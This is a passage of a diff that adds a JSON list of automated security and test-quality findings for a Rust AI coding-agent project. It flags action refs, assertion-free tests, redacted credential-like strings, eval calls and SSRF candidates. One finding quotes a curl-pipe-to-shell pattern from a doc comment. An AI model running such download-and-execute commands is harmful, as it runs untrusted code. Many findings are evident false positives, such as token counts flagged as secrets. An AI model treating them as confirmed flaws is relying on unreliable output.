@@ -1,0 +1,1517 @@
+{
+  "schema": "cnp.leads/1",
+  "leads": [
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 23,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 24,
+      "snippet": "- uses: jlumbroso/free-disk-space@main",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 43,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 75,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 79,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 98,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 102,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 118,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 119,
+      "snippet": "- uses: jlumbroso/free-disk-space@main",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 138,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 146,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 154,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 164,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 174,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 233,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 237,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 270,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 280,
+      "snippet": "- uses: Swatinem/rust-cache@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci.yml",
+      "line": 288,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/ci_benchmarks.yml",
+      "line": 12,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 24,
+      "snippet": "uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 67,
+      "snippet": "uses: actions/upload-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 82,
+      "snippet": "uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 107,
+      "snippet": "uses: actions/upload-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 121,
+      "snippet": "uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 154,
+      "snippet": "uses: actions/upload-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 172,
+      "snippet": "uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 175,
+      "snippet": "uses: actions/download-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 181,
+      "snippet": "uses: actions/download-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 187,
+      "snippet": "uses: actions/download-artifact@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 213,
+      "snippet": "uses: softprops/action-gh-release@v2",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/release.yml",
+      "line": 228,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/security-audit.yml",
+      "line": 20,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "code",
+      "rule": "workflow-injection",
+      "file": ".github/workflows/security-audit.yml",
+      "line": 45,
+      "snippet": "- uses: actions/checkout@v4",
+      "check": "workflow runs untrusted input or uses a mutable action ref"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/bad-manifest/main.js",
+      "line": null,
+      "snippet": "6 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/claude-mcp/index.js",
+      "line": null,
+      "snippet": "12 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/claude-todo/index.js",
+      "line": null,
+      "snippet": "32 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/codex-weather/main.js",
+      "line": null,
+      "snippet": "18 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/collider/main.js",
+      "line": null,
+      "snippet": "16 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/escape-attempt/main.js",
+      "line": null,
+      "snippet": "17 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/future-api/main.js",
+      "line": null,
+      "snippet": "8 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "assets/plugins/fixtures/loop-forever/main.js",
+      "line": null,
+      "snippet": "9 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "code",
+      "rule": "shell-interpolation",
+      "file": "crates/codemason-agent/src/agent/mod.rs",
+      "line": 1536,
+      "snippet": "let output = crate::child_process::run_with_deadline(&mut cmd, None, GIT_CONTEXT_TIMEOUT)",
+      "check": "shell command built from a value"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-agent/src/compaction/estimator.rs",
+      "line": 434,
+      "snippet": "if reported_tokens == 0 {",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-agent/src/compaction/runner.rs",
+      "line": 537,
+      "snippet": "let summary_output_cap = if output_tokens == 0 {",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-agent/src/compaction/runner.rs",
+      "line": 628,
+      "snippet": "let compression_ratio = if compressed_tokens == 0 {",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "code",
+      "rule": "shell-interpolation",
+      "file": "crates/codemason-agent/src/hooks/mod.rs",
+      "line": 609,
+      "snippet": "crate::child_process::run_with_deadline(cmd, payload.map(String::into_bytes), timeout)?",
+      "check": "shell command built from a value"
+    },
+    {
+      "kind": "code",
+      "rule": "shell-interpolation",
+      "file": "crates/codemason-agent/src/lib.rs",
+      "line": 23,
+      "snippet": "mod child_process;",
+      "check": "shell command built from a value"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-agent/src/research_adapter.rs",
+      "line": 618,
+      "snippet": "let mut page = self.fetch(url).await?;",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-agent/src/research_adapter.rs",
+      "line": 627,
+      "snippet": "async fn fetch(&self, url: &str) -> Result<WebFetchedPage> {",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "shell-interpolation",
+      "file": "crates/codemason-agent/src/session/verification.rs",
+      "line": 138,
+      "snippet": "let run = match crate::child_process::run_with_deadline(&mut cmd, None, VERIFICATION_TIMEOUT) {",
+      "check": "shell command built from a value"
+    },
+    {
+      "kind": "code",
+      "rule": "shell-interpolation",
+      "file": "crates/codemason-agent/src/tool/os_info.rs",
+      "line": 1433,
+      "snippet": "crate::child_process::run_with_deadline(command, None, timeout)",
+      "check": "shell command built from a value"
+    },
+    {
+      "kind": "test",
+      "rule": "reads-source-text",
+      "file": "crates/codemason-agent/tests/inline/skill_context.rs",
+      "line": null,
+      "snippet": "reads source files as text",
+      "check": "does it run the code or only match its text?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-agent/tests/support/tool_context.rs",
+      "line": null,
+      "snippet": "57 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "secret",
+      "rule": "github-token",
+      "file": "crates/codemason-agent/tests/test_autofix_watcher.rs",
+      "line": 2686,
+      "snippet": "ghp_...yz [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "private-key",
+      "file": "crates/codemason-agent/tests/test_autofix_watcher.rs",
+      "line": 2725,
+      "snippet": "----...-- [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-agent/tests/test_hardening_invariants.rs",
+      "line": 230,
+      "snippet": "sk-s...01 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "test",
+      "rule": "reads-source-text",
+      "file": "crates/codemason-agent/tests/test_sandbox_secrets.rs",
+      "line": null,
+      "snippet": "reads source files as text",
+      "check": "does it run the code or only match its text?"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-app-core/src/app/session_ops.rs",
+      "line": 991,
+      "snippet": "|| self.session.last_input_tokens == 0",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-app-core/src/app/session_ops.rs",
+      "line": 6202,
+      "snippet": "// with `token_start == token_end` rather than skipped.",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-app-core/src/app/swarm_team_test.rs",
+      "line": null,
+      "snippet": "206 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-app-core/src/app/websearch_settings.rs",
+      "line": 165,
+      "snippet": "|| self.api_key != other.api_key",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-app-core/src/context_panel.rs",
+      "line": 70,
+      "snippet": "if window == 0 || tokens == 0 {",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-app-core/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-app-core/tests/term_events/mod.rs",
+      "line": null,
+      "snippet": "238 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-app-core/tests/test_app_send_sync.rs",
+      "line": null,
+      "snippet": "16 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "secret",
+      "rule": "anthropic-key",
+      "file": "crates/codemason-app-core/tests/test_ms03_mask_secret.rs",
+      "line": 23,
+      "snippet": "sk-a...op [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "anthropic-key",
+      "file": "crates/codemason-app-core/tests/test_ms03_mask_secret.rs",
+      "line": 29,
+      "snippet": "sk-a...op [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-app-core/tests/test_slash_deep2.rs",
+      "line": 38,
+      "snippet": "sk-a...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-bench/src/data.rs",
+      "line": 840,
+      "snippet": "if digest != file.sha256 {",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-bench/tests/all.rs",
+      "line": null,
+      "snippet": "41 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-bench/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-codeindex/tests/all.rs",
+      "line": null,
+      "snippet": "126 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-codeindex/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "code",
+      "rule": "timing-compare",
+      "file": "crates/codemason-config/src/bash_lists.rs",
+      "line": 97,
+      "snippet": ".any(|entry| first_token == entry.as_str()),",
+      "check": "secret compared with ==: use a constant-time compare"
+    },
+    {
+      "kind": "secret",
+      "rule": "assigned-secret",
+      "file": "crates/codemason-config/src/config.rs",
+      "line": 4325,
+      "snippet": "glpa...xx [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "secret",
+      "rule": "assigned-secret",
+      "file": "crates/codemason-config/src/connectors.rs",
+      "line": 22,
+      "snippet": "GDRI...EN [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "secret",
+      "rule": "assigned-secret",
+      "file": "crates/codemason-config/src/openai.rs",
+      "line": 22,
+      "snippet": "sk-c...al [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "secret",
+      "rule": "assigned-secret",
+      "file": "crates/codemason-config/src/openai.rs",
+      "line": 39,
+      "snippet": "sk-c...al [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-config/tests/all.rs",
+      "line": null,
+      "snippet": "195 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-config/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "code",
+      "rule": "pipe-to-shell",
+      "file": "crates/codemason-connectors/src/descriptor.rs",
+      "line": 284,
+      "snippet": "/// `bash -c \"curl ... | sh\"` (or a path to a repository-committed binary) would",
+      "check": "downloads and runs a script"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-connectors/tests/all.rs",
+      "line": null,
+      "snippet": "100 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-gui/src/dialogs/websearch_test.rs",
+      "line": null,
+      "snippet": "463 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-gui/tests/frame/mod.rs",
+      "line": null,
+      "snippet": "90 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-gui/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "secret",
+      "rule": "anthropic-key",
+      "file": "crates/codemason-gui/tests/test_provider_dialog_masking_gui.rs",
+      "line": 21,
+      "snippet": "sk-a...op [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-gui/tests/test_provider_dialog_masking_gui.rs",
+      "line": 21,
+      "snippet": "sk-a...op [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/src/providers/bedrock.rs",
+      "line": 27,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/src/providers/bedrock_credentials.rs",
+      "line": 29,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/src/providers/bedrock_credentials.rs",
+      "line": 175,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "revoke if real; move to a secret store"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-llm/tests/all.rs",
+      "line": null,
+      "snippet": "167 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 11,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 15,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 23,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 32,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 40,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 58,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 65,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 121,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_credentials_tests.rs",
+      "line": 129,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_sigv4_tests.rs",
+      "line": 104,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_sigv4_tests.rs",
+      "line": 149,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_sigv4_tests.rs",
+      "line": 187,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_sigv4_tests.rs",
+      "line": 225,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-llm/tests/inline/bedrock_tests.rs",
+      "line": 256,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-llm/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-llm/tests/test_azure_foundry_provider.rs",
+      "line": 193,
+      "snippet": "sk-p...3c [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-llm/tests/test_m5_6_provider_consistency.rs",
+      "line": 161,
+      "snippet": "sk-p...3c [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-llm/tests/test_wire_trace.rs",
+      "line": 231,
+      "snippet": "sk-l...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "github-token",
+      "file": "crates/codemason-llm/tests/test_wire_trace.rs",
+      "line": 233,
+      "snippet": "ghp_...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/harness.rs",
+      "line": 246,
+      "snippet": ".eval(&source)",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/host_api.rs",
+      "line": 613,
+      "snippet": "let text: Result<String, _> = ctx.eval(format!(",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/lifecycle.rs",
+      "line": 527,
+      "snippet": "context.eval(&source).map_err(|e| entry_cause(&e))?;",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/runtime.rs",
+      "line": 200,
+      "snippet": "pub fn eval(&self, source: &str) -> Result<(), PluginError> {",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/runtime.rs",
+      "line": 217,
+      "snippet": "\"(function(){{ const __out = eval({source_lit}); \\",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/runtime.rs",
+      "line": 224,
+      "snippet": ".with(|ctx| ctx.eval(wrapped).map_err(|e| classify_error(&ctx, e)))",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/runtime.rs",
+      "line": 239,
+      "snippet": "\"(function(){{ const __out = eval({source_lit}); \\",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-plugins/src/runtime.rs",
+      "line": 246,
+      "snippet": ".with(|ctx| ctx.eval(wrapped).map_err(|e| classify_error(&ctx, e)))?;",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-plugins/tests/all.rs",
+      "line": null,
+      "snippet": "161 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-plugins/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/gatherer_bench.rs",
+      "line": 41,
+      "snippet": "async fn fetch(&self, url: &str) -> anyhow::Result<WebFetchedPage> {",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/gatherer_bench.rs",
+      "line": 53,
+      "snippet": "let mut page = self.fetch(url).await?;",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/gathering_bench.rs",
+      "line": 36,
+      "snippet": "async fn fetch(&self, url: &str) -> anyhow::Result<WebFetchedPage> {",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/gathering_bench.rs",
+      "line": 48,
+      "snippet": "let mut page = self.fetch(url).await?;",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/researchext_bench.rs",
+      "line": 42,
+      "snippet": "async fn fetch(&self, url: &str) -> anyhow::Result<WebFetchedPage> {",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/benches/researchext_bench.rs",
+      "line": 60,
+      "snippet": "let mut page = self.fetch(url).await?;",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
+      "file": "crates/codemason-research/src/web_gatherer.rs",
+      "line": 953,
+      "snippet": "crate::run_counters::record_fetch(page.body.len());",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "code",
+      "rule": "ssrf-candidate",
